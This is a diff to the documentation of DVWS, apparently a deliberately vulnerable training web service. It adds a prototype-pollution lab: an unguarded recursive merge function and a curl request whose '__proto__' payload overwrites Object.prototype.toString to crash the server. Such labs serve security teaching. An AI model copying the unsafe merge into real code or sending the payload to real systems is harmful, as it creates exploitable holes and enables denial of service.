@@ -11,13 +11,49 @@ Within DVWS, a prototype pollution vulnerability exists within the file upload a
 ![dvwspp1](https://github.com/snoopysecurity/Public/raw/master/dvws/pp1.png)
 
 
-A prototype polltion vulnerability exists in `express-fileupload` <1.1.10 where if the `parseNested` option is enabled, it is possible to send a corrupt HTTP request which can lead to denial of service or arbitrary code execution (in some cases). More information regarding this vulnerability can be seen here: https://blog.p6.is/Real-World-JS-1/
+A prototype polltion vulnerability exists in in the app 
 
+```
+// Vulnerable merge function in controllers/storage.js
+const merge = (target, source) => {
+    for (let key in source) {
+        if (typeof source[key] === 'object' && source[key] !== null) {
+            if (!target[key]) target[key] = {};
+            merge(target[key], source[key]);
+        } else {
+            target[key] = source[key];
+        }
+    }
+    return target;
+};
 
+// Usage in post handler
+if (req.body.metadata) {
+    try {
+        const metadata = JSON.parse(req.body.metadata);
+        const fileData = {}; 
+        merge(fileData, metadata);
+    } catch (e) {
+        // ignore
+    }
+}
+```
 
+To trigger a Denial of Service by polluting `Object.prototype.toString`:
 
+1. __Obtain a JWT Token__: You need a valid token to access the endpoint. You can generate one using the secret `access` (found in `.env`) or log in to the application if running.
+2. __Send the Malicious Request__: Use `curl` to send a POST request with the `metadata` field containing the pollution payload.
 
+```bash
+# Create a dummy XML file
+echo "<root></root>" > test.xml
 
+# Send the request
+curl -X POST http://localhost:80/api/upload \
+  -H "Authorization: Bearer <YOUR_JWT_TOKEN>" \
+  -F "file=@test.xml" \
+  -F 'metadata={"__proto__": {"toString": "POLLUTED"}}'
+```
 
+__Expected Result__: The server should process the request. Since `Object.prototype.toString` is now overwritten with the string `"POLLUTED"`, subsequent operations on the server that rely on implicit string conversion of objects (which uses `.toString()`) will likely fail or throw errors, causing the application to crash or become unresponsive (Denial of Service).
 
-![dvwspp2](https://github.com/snoopysecurity/Public/raw/master/dvws/pp2.png)
